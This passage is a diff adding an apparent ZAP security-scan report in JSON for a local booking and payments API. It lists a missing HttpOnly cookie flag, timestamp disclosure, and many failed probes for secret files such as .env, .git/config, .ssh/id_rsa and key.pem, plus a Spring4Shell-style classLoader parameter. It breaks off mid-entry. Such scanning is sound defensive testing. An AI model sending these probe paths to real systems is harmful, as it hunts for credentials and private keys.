@@ -1,0 +1,4541 @@
+{
+	"@programName": "ZAP",
+	"@version": "2.17.0",
+	"@generated": "Sun, 27 Dec 2026 12:20:36",
+	"created": "2026-12-27T12:20:36.798754661Z",
+	"insights":[
+		{
+			"level": "Medium",
+			"reason": "Exceeded High",
+			"site": "http://host.docker.internal:3000",
+			"key": "insight.code.4xx",
+			"description": "Percentage of responses with status code 4xx",
+			"statistic": "96"
+		},
+		{
+			"level": "Low",
+			"reason": "Warning",
+			"site": "",
+			"key": "insight.log.warn",
+			"description": "ZAP warnings logged - see the zap.log file for details",
+			"statistic": "23"
+		},
+		{
+			"level": "Info",
+			"reason": "Informational",
+			"site": "",
+			"key": "insight.network.failure",
+			"description": "Percentage of network failures",
+			"statistic": "1"
+		},
+		{
+			"level": "Info",
+			"reason": "Informational",
+			"site": "http://host.docker.internal:3000",
+			"key": "insight.code.2xx",
+			"description": "Percentage of responses with status code 2xx",
+			"statistic": "3"
+		},
+		{
+			"level": "Info",
+			"reason": "Informational",
+			"site": "http://host.docker.internal:3000",
+			"key": "insight.endpoint.ctype.application/json",
+			"description": "Percentage of endpoints with content type application/json",
+			"statistic": "99"
+		},
+		{
+			"level": "Info",
+			"reason": "Informational",
+			"site": "http://host.docker.internal:3000",
+			"key": "insight.endpoint.ctype.text/plain",
+			"description": "Percentage of endpoints with content type text/plain",
+			"statistic": "1"
+		},
+		{
+			"level": "Info",
+			"reason": "Informational",
+			"site": "http://host.docker.internal:3000",
+			"key": "insight.endpoint.method.GET",
+			"description": "Percentage of endpoints with method GET",
+			"statistic": "31"
+		},
+		{
+			"level": "Info",
+			"reason": "Informational",
+			"site": "http://host.docker.internal:3000",
+			"key": "insight.endpoint.method.POST",
+			"description": "Percentage of endpoints with method POST",
+			"statistic": "68"
+		},
+		{
+			"level": "Info",
+			"reason": "Informational",
+			"site": "http://host.docker.internal:3000",
+			"key": "insight.endpoint.total",
+			"description": "Count of total endpoints",
+			"statistic": "406"
+		},
+		{
+			"level": "Info",
+			"reason": "Exceeded Low",
+			"site": "http://host.docker.internal:3000",
+			"key": "insight.response.slow",
+			"description": "Percentage of slow responses",
+			"statistic": "22"
+		}
+	],
+	"site":[ 
+		{
+			"@name": "http://host.docker.internal:3000",
+			"@host": "host.docker.internal",
+			"@port": "3000",
+			"@ssl": "false",
+			"alerts": [ 
+				{
+					"pluginid": "10010",
+					"alertRef": "10010",
+					"alert": "Cookie No HttpOnly Flag",
+					"name": "Cookie No HttpOnly Flag",
+					"riskcode": "1",
+					"confidence": "2",
+					"riskdesc": "Low (Medium)",
+					"desc": "<p>A cookie has been set without the HttpOnly flag, which means that the cookie can be accessed by JavaScript. If a malicious script can be run on this page then the cookie will be accessible and can be transmitted to another site. If this is a session cookie then session hijacking may be possible.</p>",
+					"instances":[ 
+						{
+							"id": "154",
+							"uri": "http://host.docker.internal:3000/auth/csrf",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/csrf",
+							"method": "GET",
+							"param": "cowork_csrf",
+							"attack": "",
+							"evidence": "Set-Cookie: cowork_csrf",
+							"otherinfo": ""
+						}
+					],
+					"count": "1",
+					"systemic": false,
+					"solution": "<p>Ensure that the HttpOnly flag is set for all cookies.</p>",
+					"otherinfo": "",
+					"reference": "<p>https://community.owasp.org/HttpOnly</p>",
+					"cweid": "1004",
+					"wascid": "13",
+					"sourceid": "6"
+				},
+				{
+					"pluginid": "10096",
+					"alertRef": "10096",
+					"alert": "Timestamp Disclosure - Unix",
+					"name": "Timestamp Disclosure - Unix",
+					"riskcode": "1",
+					"confidence": "1",
+					"riskdesc": "Low (Low)",
+					"desc": "<p>A timestamp was disclosed by the application/web server. - Unix</p>",
+					"instances":[ 
+						{
+							"id": "153",
+							"uri": "http://host.docker.internal:3000/auth/me",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/me",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "1798373577",
+							"otherinfo": "1798373577, which evaluates to: 2026-12-27 12:12:57."
+						},
+						{
+							"id": "157",
+							"uri": "http://host.docker.internal:3000/metrics",
+							"nodeName": "http:\/\/host.docker.internal:3000\/metrics",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "1798372631",
+							"otherinfo": "1798372631, which evaluates to: 2026-12-27 11:57:11."
+						}
+					],
+					"count": "2",
+					"systemic": false,
+					"solution": "<p>Manually confirm that the timestamp data is not sensitive, and that the data cannot be aggregated to disclose exploitable patterns.</p>",
+					"otherinfo": "<p>1798373577, which evaluates to: 2026-12-27 12:12:57.</p>",
+					"reference": "<p>https://cwe.mitre.org/data/definitions/200.html</p>",
+					"cweid": "497",
+					"wascid": "13",
+					"sourceid": "9"
+				},
+				{
+					"pluginid": "100000",
+					"alertRef": "100000-1",
+					"alert": "A Client Error response code was returned by the server",
+					"name": "A Client Error response code was returned by the server",
+					"riskcode": "0",
+					"confidence": "3",
+					"riskdesc": "Informational (High)",
+					"desc": "<p>A response code of 404 was returned by the server.</p><p>This may indicate that the application is failing to handle unexpected input correctly.</p><p>Raised by the 'Alert on HTTP Response Code Error' script</p>",
+					"instances":[ 
+						{
+							"id": "19",
+							"uri": "http://host.docker.internal:3000",
+							"nodeName": "http:\/\/host.docker.internal:3000",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "1539",
+							"uri": "http://host.docker.internal:3000?aaa=bbb",
+							"nodeName": "http:\/\/host.docker.internal:3000 (aaa)",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1533",
+							"uri": "http://host.docker.internal:3000?class.module.classLoader.DefaultAssertionStatus=nonsense",
+							"nodeName": "http:\/\/host.docker.internal:3000 (class.module.classLoader.DefaultAssertio...)",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2488",
+							"uri": "http://host.docker.internal:3000/",
+							"nodeName": "http:\/\/host.docker.internal:3000\/",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2735",
+							"uri": "http://host.docker.internal:3000/.DS_Store",
+							"nodeName": "http:\/\/host.docker.internal:3000\/.DS_Store",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2764",
+							"uri": "http://host.docker.internal:3000/._darcs",
+							"nodeName": "http:\/\/host.docker.internal:3000\/._darcs",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2763",
+							"uri": "http://host.docker.internal:3000/.bzr",
+							"nodeName": "http:\/\/host.docker.internal:3000\/.bzr",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2696",
+							"uri": "http://host.docker.internal:3000/.env",
+							"nodeName": "http:\/\/host.docker.internal:3000\/.env",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2719",
+							"uri": "http://host.docker.internal:3000/.git/config",
+							"nodeName": "http:\/\/host.docker.internal:3000\/.git\/config",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2762",
+							"uri": "http://host.docker.internal:3000/.hg",
+							"nodeName": "http:\/\/host.docker.internal:3000\/.hg",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2682",
+							"uri": "http://host.docker.internal:3000/.htaccess",
+							"nodeName": "http:\/\/host.docker.internal:3000\/.htaccess",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2714",
+							"uri": "http://host.docker.internal:3000/.idea/WebServers.xml",
+							"nodeName": "http:\/\/host.docker.internal:3000\/.idea\/WebServers.xml",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2736",
+							"uri": "http://host.docker.internal:3000/.php_cs.cache",
+							"nodeName": "http:\/\/host.docker.internal:3000\/.php_cs.cache",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2747",
+							"uri": "http://host.docker.internal:3000/.ssh/id_dsa",
+							"nodeName": "http:\/\/host.docker.internal:3000\/.ssh\/id_dsa",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2746",
+							"uri": "http://host.docker.internal:3000/.ssh/id_rsa",
+							"nodeName": "http:\/\/host.docker.internal:3000\/.ssh\/id_rsa",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2721",
+							"uri": "http://host.docker.internal:3000/.svn/entries",
+							"nodeName": "http:\/\/host.docker.internal:3000\/.svn\/entries",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2722",
+							"uri": "http://host.docker.internal:3000/.svn/wc.db",
+							"nodeName": "http:\/\/host.docker.internal:3000\/.svn\/wc.db",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2709",
+							"uri": "http://host.docker.internal:3000/.zap5018617989403362637",
+							"nodeName": "http:\/\/host.docker.internal:3000\/.zap5018617989403362637",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "11",
+							"uri": "http://host.docker.internal:3000/8935156983976511754",
+							"nodeName": "http:\/\/host.docker.internal:3000\/8935156983976511754",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2765",
+							"uri": "http://host.docker.internal:3000/BitKeeper",
+							"nodeName": "http:\/\/host.docker.internal:3000\/BitKeeper",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2750",
+							"uri": "http://host.docker.internal:3000/CHANGELOG.txt",
+							"nodeName": "http:\/\/host.docker.internal:3000\/CHANGELOG.txt",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2723",
+							"uri": "http://host.docker.internal:3000/CVS/root",
+							"nodeName": "http:\/\/host.docker.internal:3000\/CVS\/root",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2737",
+							"uri": "http://host.docker.internal:3000/DEADJOE",
+							"nodeName": "http:\/\/host.docker.internal:3000\/DEADJOE",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2732",
+							"uri": "http://host.docker.internal:3000/FileZilla.xml",
+							"nodeName": "http:\/\/host.docker.internal:3000\/FileZilla.xml",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "390",
+							"uri": "http://host.docker.internal:3000/WEB-INF/applicationContext.xml",
+							"nodeName": "http:\/\/host.docker.internal:3000\/WEB-INF\/applicationContext.xml",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "382",
+							"uri": "http://host.docker.internal:3000/WEB-INF/web.xml",
+							"nodeName": "http:\/\/host.docker.internal:3000\/WEB-INF\/web.xml",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2729",
+							"uri": "http://host.docker.internal:3000/WS_FTP.INI",
+							"nodeName": "http:\/\/host.docker.internal:3000\/WS_FTP.INI",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2727",
+							"uri": "http://host.docker.internal:3000/WS_FTP.ini",
+							"nodeName": "http:\/\/host.docker.internal:3000\/WS_FTP.ini",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2734",
+							"uri": "http://host.docker.internal:3000/WinSCP.ini",
+							"nodeName": "http:\/\/host.docker.internal:3000\/WinSCP.ini",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2761",
+							"uri": "http://host.docker.internal:3000/_framework/blazor.boot.json",
+							"nodeName": "http:\/\/host.docker.internal:3000\/_framework\/blazor.boot.json",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2760",
+							"uri": "http://host.docker.internal:3000/_wpeprivate/config.json",
+							"nodeName": "http:\/\/host.docker.internal:3000\/_wpeprivate\/config.json",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2748",
+							"uri": "http://host.docker.internal:3000/adminer.php",
+							"nodeName": "http:\/\/host.docker.internal:3000\/adminer.php",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2739",
+							"uri": "http://host.docker.internal:3000/app/etc/local.xml",
+							"nodeName": "http:\/\/host.docker.internal:3000\/app\/etc\/local.xml",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "20",
+							"uri": "http://host.docker.internal:3000/auth",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "1536",
+							"uri": "http://host.docker.internal:3000/auth?class.module.classLoader.DefaultAssertionStatus=nonsense",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth (class.module.classLoader.DefaultAssertio...)",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2489",
+							"uri": "http://host.docker.internal:3000/auth/",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2694",
+							"uri": "http://host.docker.internal:3000/auth/.env",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/.env",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2681",
+							"uri": "http://host.docker.internal:3000/auth/.htaccess",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/.htaccess",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "12",
+							"uri": "http://host.docker.internal:3000/auth/1891825361174443412",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/1891825361174443412",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2708",
+							"uri": "http://host.docker.internal:3000/auth/actuator/health",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/actuator\/health",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "1519",
+							"uri": "http://host.docker.internal:3000/auth/login?class.module.classLoader.DefaultAssertionStatus=nonsense",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/login (class.module.classLoader.DefaultAssertio...)({email,password})",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "413",
+							"uri": "http://host.docker.internal:3000/auth/logout?-s",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/logout (-s)",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "1520",
+							"uri": "http://host.docker.internal:3000/auth/logout?class.module.classLoader.DefaultAssertionStatus=nonsense",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/logout (class.module.classLoader.DefaultAssertio...)",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "1524",
+							"uri": "http://host.docker.internal:3000/auth/refresh?class.module.classLoader.DefaultAssertionStatus=nonsense",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/refresh (class.module.classLoader.DefaultAssertio...)({refreshToken})",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2666",
+							"uri": "http://host.docker.internal:3000/auth/trace.axd",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/trace.axd",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "4",
+							"uri": "http://host.docker.internal:3000/bookings",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "1537",
+							"uri": "http://host.docker.internal:3000/bookings?class.module.classLoader.DefaultAssertionStatus=nonsense",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings (class.module.classLoader.DefaultAssertio...)",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "1522",
+							"uri": "http://host.docker.internal:3000/bookings?class.module.classLoader.DefaultAssertionStatus=nonsense",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings (class.module.classLoader.DefaultAssertio...)({spaceId,startsAt,endsAt})",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "2491",
+							"uri": "http://host.docker.internal:3000/bookings/",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings\/",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "2701",
+							"uri": "http://host.docker.internal:3000/bookings/.env",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings\/.env",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "2688",
+							"uri": "http://host.docker.internal:3000/bookings/.htaccess",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings\/.htaccess",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "13",
+							"uri": "http://host.docker.internal:3000/bookings/978651300917364231",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings\/978651300917364231",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "6",
+							"uri": "http://host.docker.internal:3000/bookings/bookingId",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings\/bookingId",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "1538",
+							"uri": "http://host.docker.internal:3000/bookings/bookingId?class.module.classLoader.DefaultAssertionStatus=nonsense",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings\/bookingId (class.module.classLoader.DefaultAssertio...)",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "2492",
+							"uri": "http://host.docker.internal:3000/bookings/bookingId/",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings\/bookingId\/",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "2697",
+							"uri": "http://host.docker.internal:3000/bookings/bookingId/.env",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings\/bookingId\/.env",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2683",
+							"uri": "http://host.docker.internal:3000/bookings/bookingId/.htaccess",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings\/bookingId\/.htaccess",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "14",
+							"uri": "http://host.docker.internal:3000/bookings/bookingId/49781250002190220",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings\/bookingId\/49781250002190220",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "1521",
+							"uri": "http://host.docker.internal:3000/bookings/bookingId/payment?class.module.classLoader.DefaultAssertionStatus=nonsense",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings\/bookingId\/payment (class.module.classLoader.DefaultAssertio...)",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "9",
+							"uri": "http://host.docker.internal:3000/bookings/bookingId/qr",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings\/bookingId\/qr",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "1534",
+							"uri": "http://host.docker.internal:3000/bookings/bookingId/qr?class.module.classLoader.DefaultAssertionStatus=nonsense",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings\/bookingId\/qr (class.module.classLoader.DefaultAssertio...)",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "2493",
+							"uri": "http://host.docker.internal:3000/bookings/bookingId/qr/",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings\/bookingId\/qr\/",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "2667",
+							"uri": "http://host.docker.internal:3000/bookings/bookingId/trace.axd",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings\/bookingId\/trace.axd",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2675",
+							"uri": "http://host.docker.internal:3000/bookings/trace.axd",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings\/trace.axd",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "2752",
+							"uri": "http://host.docker.internal:3000/composer.json",
+							"nodeName": "http:\/\/host.docker.internal:3000\/composer.json",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2753",
+							"uri": "http://host.docker.internal:3000/composer.lock",
+							"nodeName": "http:\/\/host.docker.internal:3000\/composer.lock",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2717",
+							"uri": "http://host.docker.internal:3000/config/database.yml",
+							"nodeName": "http:\/\/host.docker.internal:3000\/config\/database.yml",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2715",
+							"uri": "http://host.docker.internal:3000/config/databases.yml",
+							"nodeName": "http:\/\/host.docker.internal:3000\/config\/databases.yml",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2725",
+							"uri": "http://host.docker.internal:3000/core",
+							"nodeName": "http:\/\/host.docker.internal:3000\/core",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2664",
+							"uri": "http://host.docker.internal:3000/elmah.axd",
+							"nodeName": "http:\/\/host.docker.internal:3000\/elmah.axd",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2730",
+							"uri": "http://host.docker.internal:3000/filezilla.xml",
+							"nodeName": "http:\/\/host.docker.internal:3000\/filezilla.xml",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2758",
+							"uri": "http://host.docker.internal:3000/i.php",
+							"nodeName": "http:\/\/host.docker.internal:3000\/i.php",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2745",
+							"uri": "http://host.docker.internal:3000/id_dsa",
+							"nodeName": "http:\/\/host.docker.internal:3000\/id_dsa",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2744",
+							"uri": "http://host.docker.internal:3000/id_rsa",
+							"nodeName": "http:\/\/host.docker.internal:3000\/id_rsa",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2757",
+							"uri": "http://host.docker.internal:3000/info.php",
+							"nodeName": "http:\/\/host.docker.internal:3000\/info.php",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2743",
+							"uri": "http://host.docker.internal:3000/key.pem",
+							"nodeName": "http:\/\/host.docker.internal:3000\/key.pem",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2712",
+							"uri": "http://host.docker.internal:3000/lfm.php",
+							"nodeName": "http:\/\/host.docker.internal:3000\/lfm.php",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2742",
+							"uri": "http://host.docker.internal:3000/myserver.key",
+							"nodeName": "http:\/\/host.docker.internal:3000\/myserver.key",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "29",
+							"uri": "http://host.docker.internal:3000/payments",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "1547",
+							"uri": "http://host.docker.internal:3000/payments?class.module.classLoader.DefaultAssertionStatus=nonsense",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments (class.module.classLoader.DefaultAssertio...)",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2494",
+							"uri": "http://host.docker.internal:3000/payments/",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2695",
+							"uri": "http://host.docker.internal:3000/payments/.env",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/.env",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2685",
+							"uri": "http://host.docker.internal:3000/payments/.htaccess",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/.htaccess",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "15",
+							"uri": "http://host.docker.internal:3000/payments/9074930255078114065",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/9074930255078114065",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2668",
+							"uri": "http://host.docker.internal:3000/payments/trace.axd",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/trace.axd",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2756",
+							"uri": "http://host.docker.internal:3000/phpinfo.php",
+							"nodeName": "http:\/\/host.docker.internal:3000\/phpinfo.php",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2741",
+							"uri": "http://host.docker.internal:3000/privatekey.key",
+							"nodeName": "http:\/\/host.docker.internal:3000\/privatekey.key",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "38",
+							"uri": "http://host.docker.internal:3000/qr",
+							"nodeName": "http:\/\/host.docker.internal:3000\/qr",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "1552",
+							"uri": "http://host.docker.internal:3000/qr?class.module.classLoader.DefaultAssertionStatus=nonsense",
+							"nodeName": "http:\/\/host.docker.internal:3000\/qr (class.module.classLoader.DefaultAssertio...)",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2496",
